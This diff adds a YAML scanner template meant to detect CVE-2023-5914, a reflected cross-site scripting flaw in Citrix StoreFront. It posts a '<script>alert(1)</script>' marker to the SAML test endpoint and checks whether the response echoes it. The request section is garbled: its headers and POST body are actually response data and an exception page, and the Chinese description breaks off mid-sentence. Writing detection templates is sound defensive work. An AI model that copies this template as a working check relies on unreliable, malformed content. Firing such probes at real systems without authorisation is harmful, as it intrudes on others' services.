@@ -1,0 +1,85 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2143
+CVEId: CVE-2023-5914
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /Citrix/teststoreAuth/SamlTest
+    Headers: |-
+      Content-Type: text/html; charset=utf-8
+      Server: Microsoft-IIS/10.0
+      Set-Cookie: Citrix_AuthSvc=qfa2vmj5vg2kb2xhvqakygh4; path=/Citrix/teststoreAuth; secure; HttpOnly; SameSite=Lax
+      Date: Mon, 04 Sep 2023 06:00:02 GMT
+    PostData: |-
+      <html><body><h1>Exception</h1><div>System.Xml.XmlException: '<script>alert(1)</script>' is an invalid xml:space value. Line 1, position 6.
+      at System.Xml.XmlTextReaderImpl.Throw(Exception e)
+      at System.Xml.XmlTextReaderImpl.OnXmlReservedAttribute(NodeData attr)
+      at System.Xml.XmlTextReaderImpl.ParseAttributes()
+      at System.Xml.XmlTextReaderImpl.ParseElement()
+      at System.Xml.XmlTextReaderImpl.ParseDocumentContent()
+      at System.Xml.XmlLoader.Load(XmlDocument doc, XmlReader reader, Boolean preserveWhitespace)
+      at System.Xml.XmlDocument.Load(XmlReader reader)
+      at System.Xml.XmlDocument.LoadXml(String xml)
+      at Citrix.DeliveryServices.Authentication.Saml20.SamlProtocol.GetSamlAttributeFromResponse(String signInResponseResult)
+      at Citrix.DeliveryServices.Authentication.Saml20.SamlManager.ProcessSamlResponse(String base64EncodedResponse, Boolean compressed)
+      at Citrix.DeliveryServices.Authentication.Saml20.Forms.Controllers.SamlTestController.Test()</div></body></html>
+    AdditionalParams: ""
+    Remark: 探测请求：注入反射型脚本标记，检查是否原样回显
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: <script>alert(1)
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-79
+CvssScore: "7.5"
+Fingerprint: ""
+Tech:
+  - citrix
+Tags:
+  - xss
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 继续Citrix传奇：CVE-2023-5914和CVE-2023-6184
+    Description: |-
+      2023 年底，Assetnote的安全研究团队发现了Citrix两个漏洞，他们与 Citrix 团队合作披露了该信息。 Citrix StoreFront 是一个为用户聚合和呈现来自本地和混合部署的虚拟应用程序和桌面资源的企业应用程序商店，Citrix Session Recording 中的 CVE-2023-6184，它捕获并存储屏幕更新，包括鼠标活动和可视的显示输出。 这两个应用程序都是用 C# 编写的，从源代码分析的角度来看，发现的漏洞很有趣，因为它们都滥用了 C# 生态系统的‘怪癖’。对于 Citrix StoreFront，该团队发现了 CVE-2023-5914，这是一个跨站点脚本问题，无需身份验证即可利用，此漏洞可通过在 SSO 流中的 XML 解析过程中强制显示错误消息来利用。对于 Citrix Session Recording，该团队发现了 CVE-2023-618
+      注入反射型脚本标记，响应原样回显标记即判定（未过滤/未编码）。
+      输出被编码/过滤、上下文为非 HTML 时漏报。
+    Solution: 对输出做 HTML 实体编码；启用 CSP；对输入做过滤。
+    AffectedProducts: 继续Citrix传奇：CVE-2023-5914和CVE-2023-6184
+  en:
+    Name: Citrix Reflected XSS
+    Description: |-
+      Injects a reflected script marker; the response echoing it verbatim (unfiltered/unencoded) confirms it.
+      Misses when output is encoded/filtered or the context is not HTML.
+    Solution: HTML-encode output; enable CSP; filter input.
+    AffectedProducts: Citrix
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2023-5914
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
